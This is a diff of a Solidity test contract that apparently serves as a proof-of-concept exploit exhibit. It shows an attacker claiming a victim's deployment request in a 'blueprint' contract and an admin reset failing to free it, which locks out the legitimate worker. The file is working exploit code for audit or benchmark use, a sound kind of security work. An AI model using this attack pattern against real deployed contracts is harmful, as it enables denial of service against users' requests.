@@ -1,84 +1,54 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L10_r1 is ExhibitHarness {
+    address constant VICTIM = address(0xCAFE);
+    address constant ATTACKER = address(0xBEEF);
+    address constant WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+
+    function _createRequest(address user, bytes32 pid) private returns (bytes32 req) {
+        vm.prank(user);
+        req = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "serverURL");
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
+        _impact("cond_admin_action", 1);
+        _attacker(ATTACKER);
 
-        _setupPayment();
+        bytes32 pid1 = bytes32(uint256(0x1111));
+        bytes32 pid2 = bytes32(uint256(0x2222));
+        bytes32 req1 = _createRequest(VICTIM, pid1);
+        bytes32 req2 = _createRequest(VICTIM, pid2);
 
-        address victimA = address(0xB0B);
-        address victimB = address(0xCAFE);
-        address attacker = address(0xA77AC);
-        _victim(victimA);
-        _victim(victimB);
-        _attacker(attacker);
-
-        _fundAndApprove(victimA);
-        _fundAndApprove(victimB);
-
-        bytes32 projectA = keccak256("projectA");
-        bytes32 projectB = keccak256("projectB");
-
-        bytes32 requestA = _createAgent(victimA, projectA);
-        bytes32 requestB = _createAgent(victimB, projectB);
-
-        // Probe 1: legitimate worker claims victim A's request -> succeeds
-        vm.prank(workerAddress);
-        (bool okBefore,) = _probe(
-            "claimDeploymentRequest",
+        vm.startPrank(WORKER);
+        bool okBefore = _probe(
+            "workerClaim",
             address(blueprint),
-            abi.encodeWithSelector(BlueprintCore.submitDeploymentRequest.selector, projectA, requestA)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, req1)
         );
-        assertTrue(okBefore, "legit claim before attack should succeed");
+        vm.stopPrank();
+        assertTrue(okBefore, "legit worker could not claim before attack");
 
-        // Attack: attacker claims victim B's request and never fulfills it
-        vm.prank(attacker);
-        blueprint.submitDeploymentRequest(projectB, requestB);
+        vm.prank(ATTACKER);
+        blueprint.submitDeploymentRequest(pid2, req2);
 
-        // Admin attempts remediation via the only reset function
-        blueprint.resetAgentCreationStatus(victimB, 0);
+        // Admin mitigation attempt: reset agent creation status for the victim.
+        blueprint.resetAgentCreationStatus(VICTIM, 1);
 
-        // Reset does not clear the stuck deployment request status or worker
-        (uint8 status, address deployWorker) = _requestStatus(requestB);
-        assertEq(status, 2, "status remains Pickup");
-        assertEq(deployWorker, attacker, "deployWorker remains attacker");
+        (, address dw) = blueprint.requestDeploymentStatus(req2);
+        assertEq(dw, ATTACKER, "reset freed worker binding");
 
-        // Probe 2: legitimate worker cannot claim victim B's request anymore
-        vm.prank(workerAddress);
-        (bool okAfter,) = _probe(
-            "claimDeploymentRequest",
+        vm.startPrank(WORKER);
+        bool okAfter = _probe(
+            "workerClaim",
             address(blueprint),
-            abi.encodeWithSelector(BlueprintCore.submitDeploymentRequest.selector, projectB, requestB)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, req2)
         );
-        assertFalse(okAfter, "legit claim after attack should revert");
-    }
-
-    function _setupPayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-    }
-
-    function _fundAndApprove(address user) private {
-        mockToken.mint(user, 1000e18);
-        vm.prank(user);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _createAgent(address user, bytes32 projectId) private returns (bytes32) {
-        vm.prank(user);
-        return blueprint.createAgentWithToken(
-            projectId, "base64Proposal", address(0), "serverURL", address(mockToken)
-        );
-    }
-
-    function _requestStatus(bytes32 requestID) private view returns (uint8, address) {
-        (bool ok, bytes memory data) = address(blueprint).staticcall(
-            abi.encodeWithSignature("requestDeploymentStatus(bytes32)", requestID)
-        );
-        require(ok, "status query failed");
-        return abi.decode(data, (uint8, address));
+        vm.stopPrank();
+        assertFalse(okAfter, "legit worker could claim after reset");
     }
 }
